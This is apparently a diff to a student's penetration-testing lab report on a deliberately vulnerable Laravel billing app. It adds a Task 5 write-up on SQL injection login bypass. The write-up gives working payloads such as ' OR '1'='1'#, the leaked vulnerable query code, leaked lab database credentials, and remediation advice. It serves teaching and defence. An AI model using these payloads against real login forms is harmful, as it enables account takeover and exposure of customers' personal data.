@@ -12,8 +12,8 @@
 | 2 | Map the Application | ✅ Done | Prerequisite |
 | 3 | Recon: Information Disclosure | ✅ Done | Elective |
 | 4 | Reflected XSS | ✅ Done | Elective |
-| 5 | SQLi Authentication Bypass | ⏳ In progress | **Required** |
-| 8 | Verbose SQLi Extraction | ⬜ | Elective |
+| 5 | SQLi Authentication Bypass | ✅ Done | **Required** |
+| 8 | Verbose SQLi Extraction | ⏳ In progress | Elective |
 | 10 | sqlmap Automation | ⬜ | **Required** |
 | 13 | Upload Filter Bypass | ⬜ | **Required** |
 
@@ -67,12 +67,14 @@
 | `/home/pdf` | POST | customer | My Dashboard | `month`, `year` |
 | `/uploads/` | GET | **anyone** | (not linked) | directory listing ("Index of /uploads") |
 | `/logout` | POST | customer | user menu | `_token` |
-| `/admin/*` staff pages | — | staff | _added after Task 5 staff bypass_ | — |
+| `/admin` (`/admin/store`, `/admin/updaterate`) | GET/POST | staff | Admin Dashboard | bill fields (Customer Id, readings, month, year), rate |
+| `/admin/customers` | GET | staff | Customers | `q` (name / email / address search) |
+| `/admin/tools` (`/admin/tools/ping`) | GET | staff | Diagnostics | `host` |
 
 **Role matrix**
 - **Anonymous:** Bill Lookup, Quick Check, Login, Register, Staff login
 - **Customer:** everything above, plus My Dashboard, My Account, Upload Documents
-- **Staff:** Admin Dashboard, Customers, Diagnostics (added after Task 5)
+- **Staff:** Admin Dashboard (add bill, update rate), Customers, Diagnostics (confirmed in Task 5)
 
 **Evidence**
 
@@ -218,7 +220,62 @@ NOTES
 
 ## Task 5: SQL Injection Authentication Bypass (Required)
 
-_Pending_
+**Goal:** Log in to the customer portal and the staff portal without knowing any password.
+
+**Probe: is the email field injectable?**
+
+| Email input | Result | Meaning |
+|---|---|---|
+| `test'-- -` | "These credentials do not match our records." | The quote is closed and the rest is commented out, leaving valid SQL with no match |
+| input with an unbalanced `'` | Laravel **"Whoops!"** debug page: `SQLSTATE[42000]` MariaDB error 1064 | The input goes into the SQL text and breaks it |
+
+The debug page leaked the vulnerable controller code itself:
+```php
+// BUG: credentials are concatenated into a raw SQL statement instead of
+// being bound as parameters ...
+$sql = "SELECT * FROM users WHERE email = '" . $email . "' "
+     . "AND password = MD5('" . $password . "') LIMIT 1";
+$user = DB::selectOne($sql);
+if ($user) { Auth::loginUsingId($user->id, $remember); ... }
+```
+Its **Environment & details** panel also showed `APP_DEBUG=true`, `APP_ENV=local`, the `APP_KEY`, the database credentials (`electraapp` / `electra123` @ `127.0.0.1:3306`), and `DOCUMENT_ROOT=/var/www/electra/public`.
+
+**Exploit**
+
+| Login form | Email payload | Password | Logged in as |
+|---|---|---|---|
+| Customer `/login` | `' OR '1'='1'#` | anything | **Marcus Holloway** (the first row in `users`) |
+| Customer `/login` | `' OR email='d.okafor@electra.lab'#` | anything | **Daniel Okafor**, a chosen victim |
+| Staff `/admin/login` | `' OR '1'='1'#` | anything | **Anita Deshmukh (staff)**, Billing Console |
+
+What the server runs for the first payload:
+```sql
+SELECT * FROM users WHERE email = '' OR '1'='1'#' AND password = MD5('...') LIMIT 1
+```
+`'1'='1'` is always true, so the `WHERE` clause matches every row, and `#` comments out the password check. The app logs in as whichever row comes back first.
+
+**Evidence**
+
+📸 _Drop `T05-01a-quote-comment-normal-failure.png` here_: `test'-- -` gives a normal failed login
+
+📸 _Drop `T05-01b-login-whoops-sql-error.png` here_: an unbalanced quote crashes the query into the Laravel debug page
+
+📸 _Drop `T05-02-customer-bypass-marcus-dashboard.png` here_: the customer dashboard as Marcus Holloway; the browser's save-password prompt shows the payload as the "username"
+
+📸 _Drop `T05-03-targeted-bypass-daniel-okafor.png` here_: a targeted bypass into Daniel Okafor's account
+
+📸 _Drop `T05-04-staff-bypass-billing-console.png` here_: the staff Billing Console as Anita Deshmukh, with no password
+
+📸 _Drop `T05-05-staff-customer-directory.png` here_: the staff Customer Directory, which lists every customer's name, email, connection ID, and address
+
+📸 _Drop `T05-06-staff-network-diagnostics.png` here_: the staff Network Diagnostics (ping) tool, now reachable
+
+**What this reveals to an attacker**
+- **Any customer account** can be entered by email address alone, and no password is needed.
+- **Full staff access**: issuing bills, changing the tariff rate, the whole customer directory (personal data), and a ping tool that runs server-side commands (a command injection candidate).
+- The debug page hands over source code, secrets, and file paths to anyone who sends one bad quote.
+
+**Fix:** Use prepared statements with bound parameters, for example `DB::select('SELECT * FROM users WHERE email = ?', [$email])` or `User::where('email', $email)->first()`, and check the password with `Hash::check()` against a bcrypt or argon2 hash. Set `APP_DEBUG=false` in production. Use the same generic message for every failed login. Rate-limit login attempts and add MFA for staff.
 
 ---
 
